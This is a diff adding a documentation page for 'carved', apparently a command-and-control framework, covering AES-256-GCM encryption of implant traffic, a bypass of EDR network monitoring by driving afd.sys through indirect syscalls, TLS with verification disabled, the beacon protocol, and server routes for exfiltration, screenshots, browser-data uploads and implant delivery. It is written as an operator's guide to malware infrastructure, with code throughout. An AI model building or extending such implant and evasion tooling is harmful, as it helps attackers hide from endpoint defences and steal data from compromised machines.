@@ -1,0 +1,281 @@
+---
+title: "C2 transport: AES-256-GCM and afd.sys bypass"
+description: "How carved uses AES-256-GCM with per-message nonces for C2 encryption, and routes traffic through afd.sys to bypass EDR userspace network monitoring entirely."
+---
+
+Every byte of C2 traffic between an implant and the server is protected by AES-256-GCM authenticated encryption. In addition to encryption, the implant communicates with Windows' core networking driver (`afd.sys`) directly — bypassing every userspace network hook an EDR might install. This page covers how both layers work, including how TLS fits in and what the beacon exchange looks like on the wire.
+
+## Encryption
+
+carved uses AES-256-GCM authenticated encryption for all implant-server communication. The scheme is implemented in `shared/crypto/crypto.go` and used symmetrically by both the implant and the server.
+
+### Key Setup
+
+The pre-shared key is a 32-byte (256-bit) value represented as a 64-character hex string. `build.sh` generates it with:
+
+```bash
+openssl rand -hex 32
+```
+
+The key is compiled into the implant via `-ldflags` and loaded at startup:
+
+```go
+// shared/crypto/crypto.go
+func SetKey(hexKey string) error {
+    k, err := hex.DecodeString(hexKey)
+    if err != nil {
+        return err
+    }
+    if len(k) != 32 {
+        return errors.New("key must be 32 bytes (64 hex chars)")
+    }
+    Key = k
+    return nil
+}
+```
+
+### Encrypt and Decrypt
+
+Each message gets a fresh random 12-byte nonce. The nonce is prepended to the ciphertext so the recipient can split them apart. `gcm.Seal` authenticates the message — any tampering causes decryption to fail with an error.
+
+```go
+// shared/crypto/crypto.go
+func Encrypt(plaintext []byte) ([]byte, error) {
+    if len(Key) == 0 {
+        return plaintext, nil
+    }
+
+    block, err := aes.NewCipher(Key)
+    if err != nil {
+        return nil, err
+    }
+
+    gcm, err := cipher.NewGCM(block)
+    if err != nil {
+        return nil, err
+    }
+
+    nonce := make([]byte, gcm.NonceSize())
+    if _, err := io.ReadFull(rand.Reader, nonce); err != nil {
+        return nil, err
+    }
+
+    ciphertext := gcm.Seal(nonce, nonce, plaintext, nil)
+    return ciphertext, nil
+}
+
+func Decrypt(ciphertext []byte) ([]byte, error) {
+    if len(Key) == 0 {
+        return ciphertext, nil
+    }
+
+    block, err := aes.NewCipher(Key)
+    if err != nil {
+        return nil, err
+    }
+
+    gcm, err := cipher.NewGCM(block)
+    if err != nil {
+        return nil, err
+    }
+
+    nonceSize := gcm.NonceSize()
+    if len(ciphertext) < nonceSize {
+        return nil, errors.New("ciphertext too short")
+    }
+
+    nonce, ciphertext := ciphertext[:nonceSize], ciphertext[nonceSize:]
+    plaintext, err := gcm.Open(nil, nonce, ciphertext, nil)
+    if err != nil {
+        return nil, err
+    }
+
+    return plaintext, nil
+}
+```
+
+### What Is Encrypted
+
+Every request and response payload sent between implant and server is encrypted:
+
+| Endpoint | Direction | Plaintext |
+|----------|-----------|-----------|
+| `POST /register` | implant → server | `ImplantMeta` JSON |
+| Response to `/register` | server → implant | `{"status":"ok"}` |
+| `POST /beacon` | implant → server | `Beacon` JSON (results) |
+| Response to `/beacon` | server → implant | `BeaconResponse` JSON (tasks) |
+| `GET /payloads/*` | server → implant | Raw payload bytes |
+
+<Note>
+  When `EncryptionKey` is empty (i.e. the implant was not built through `build.sh`) both `Encrypt` and `Decrypt` return the input unchanged. This is a development convenience — always use `build.sh` to produce operational builds with a real key.
+</Note>
+
+## HTTP Transport Layer and EDR Bypass
+
+The implant does not use Go's standard `net/http` package, WinHTTP, or Winsock. Instead, it imports the `carved4/net` package, which communicates directly with `afd.sys` — Windows' Ancillary Function Driver, the kernel component that implements TCP/IP socket operations.
+
+Userspace network monitoring performed by EDR products (DLL injection, API hooking of `ws2_32.dll`, `winhttp.dll`, or `ntdll` wrappers) cannot intercept traffic that bypasses the userspace layer entirely. The path taken is:
+
+```
+implant process
+    │
+    │  ntdll!NtDeviceIOControlFile (indirect syscall)
+    │  + IOCTLs for socket operations
+    ▼
+afd.sys  (kernel, \Device\Afd)
+    │
+    ▼
+TCP/IP stack → network
+```
+
+Because the implant calls `NtDeviceIOControlFile` with the appropriate `afd.sys` IOCTLs via indirect syscalls, the entire network path stays in the kernel. No `winhttp.dll` or `ws2_32.dll` module is loaded into the implant process.
+
+The transport implementation in `implant/pkg/transport/http.go` calls `net.Post` and `net.Get` from the `carved4/net` package, wrapping encrypt/decrypt around each call:
+
+```go
+// implant/pkg/transport/http.go
+func (t *HTTPTransport) post(endpoint string, body []byte) ([]byte, error) {
+    baseURL := t.config.ServerURL
+    if len(baseURL) > 0 && baseURL[len(baseURL)-1] == '/' {
+        baseURL = baseURL[:len(baseURL)-1]
+    }
+    url := baseURL + endpoint
+
+    encrypted, err := crypto.Encrypt(body)
+    if err != nil {
+        return nil, fmt.Errorf("encrypt failed: %w", err)
+    }
+
+    respData, err := httpRequest(url, "POST", encrypted, t.config.UserAgent)
+    if err != nil {
+        return nil, err
+    }
+
+    decrypted, err := crypto.Decrypt(respData)
+    if err != nil {
+        return nil, fmt.Errorf("decrypt failed: %w", err)
+    }
+
+    return decrypted, nil
+}
+```
+
+`httpRequest` ultimately calls `net.Post` from `carved4/net`, which drives `afd.sys` directly.
+
+<Warning>
+  The stager loaders (C, Zig, Nim, Rust) use WinHTTP for their single download request to `/implant`. Only the implant itself uses the `afd.sys` bypass. Stager network traffic is visible to userspace monitoring tools.
+</Warning>
+
+## TLS
+
+HTTPS support is optional and controlled entirely by the presence of certificate files in the server's working directory. If `server.crt` and `server.key` are found, the C2 listener upgrades to TLS automatically:
+
+```go
+// server/pkg/listeners/http.go
+certPath := "server.crt"
+keyPath := "server.key"
+_, certErr := os.Stat(certPath)
+_, keyErr := os.Stat(keyPath)
+
+if certErr == nil && keyErr == nil {
+    fmt.Printf("[+] started listener %s on %s (HTTPS)\n", l.Name, addr)
+    err = hl.server.ListenAndServeTLS(certPath, keyPath)
+} else {
+    fmt.Printf("[+] started listener %s on %s (HTTP)\n", l.Name, addr)
+    err = hl.server.ListenAndServe()
+}
+```
+
+`build.sh` generates a self-signed certificate pair when TLS is selected during the build prompt. The implant's `carved4/net` transport sets `SkipVerify: true`, so self-signed certificates are accepted without error:
+
+```go
+// implant/pkg/transport/http.go
+cfg := &net.Config{
+    UserAgent:  userAgent,
+    Headers:    make(map[string]string),
+    SkipVerify: true,
+}
+```
+
+<Tip>
+  Even without TLS, all C2 payload bytes are AES-256-GCM encrypted. TLS adds a second layer of confidentiality and also prevents passive traffic inspection by providing forward secrecy. For operational deployments, enable TLS via `build.sh`.
+</Tip>
+
+## Beacon Protocol
+
+The implant–server beacon exchange uses two JSON types defined in `shared/proto/types.go`:
+
+```go
+// shared/proto/types.go
+
+// Sent by the implant to the server on every check-in.
+type Beacon struct {
+    ImplantID string        `json:"implant_id"`
+    Results   []*TaskResult `json:"results,omitempty"`
+}
+
+// Returned by the server in response to a beacon.
+type BeaconResponse struct {
+    Tasks []*Task `json:"tasks,omitempty"`
+}
+```
+
+A full beacon cycle looks like this:
+
+```
+Implant                                         Server
+  │                                               │
+  │  POST /beacon                                 │
+  │  Body: AES-GCM( Beacon{id, [results...]} )   │
+  │ ─────────────────────────────────────────►   │
+  │                                               │  1. Decrypt body
+  │                                               │  2. Update last_seen
+  │                                               │  3. Persist TaskResults
+  │                                               │  4. Fetch pending Tasks
+  │                                               │  5. Encrypt BeaconResponse
+  │  200 OK                                       │
+  │  Body: AES-GCM( BeaconResponse{[tasks...]} ) │
+  │  ◄─────────────────────────────────────────  │
+  │                                               │
+  │  [execute tasks locally]                      │
+  │  [sleep base + jitter]                        │
+  │                                               │
+```
+
+The server response always contains the full set of pending (not-yet-sent) tasks for that implant ID. Task `Output` bytes are stored as raw bytes in the database and base64-encoded when returned to the web panel via the REST API.
+
+## Server-Side Listener Routes
+
+The C2 listener registers the following HTTP routes:
+
+```go
+// server/pkg/listeners/http.go
+hl.mux.HandleFunc("/register", hl.handleRegister)
+hl.mux.HandleFunc("/beacon",   hl.handleBeacon)
+hl.mux.HandleFunc("/payloads/", hl.handlePayload)
+hl.mux.HandleFunc("/upload",    hl.handleUpload)
+hl.mux.HandleFunc("/screenshot", hl.handleScreenshot)
+hl.mux.HandleFunc("/exfil",     hl.handleExfil)
+hl.mux.HandleFunc("/chrome",    hl.handleChromeUpload)
+hl.mux.HandleFunc("/implant",   hl.handleImplant)
+```
+
+All routes that serve or receive encrypted payloads call `crypto.Encrypt` or `crypto.Decrypt` using the same shared key. Routes that handle raw binary uploads (screenshots, exfil archives) do not apply encryption — the data is written directly to disk under the `uploads/` directory.
+
+The `/implant` endpoint additionally checks an optional `X-Download-Key` header before serving `payloads/implant.exe`:
+
+```go
+// server/pkg/listeners/http.go
+func (hl *HTTPListener) handleImplant(w http.ResponseWriter, r *http.Request) {
+    if DownloadKey != "" {
+        providedKey := r.Header.Get("X-Download-Key")
+        if providedKey != DownloadKey {
+            http.Error(w, "not found", http.StatusNotFound)
+            return
+        }
+    }
+    // ... serve payloads/implant.exe
+}
+```
+
+This prevents unauthenticated parties from downloading the implant binary from a running server.
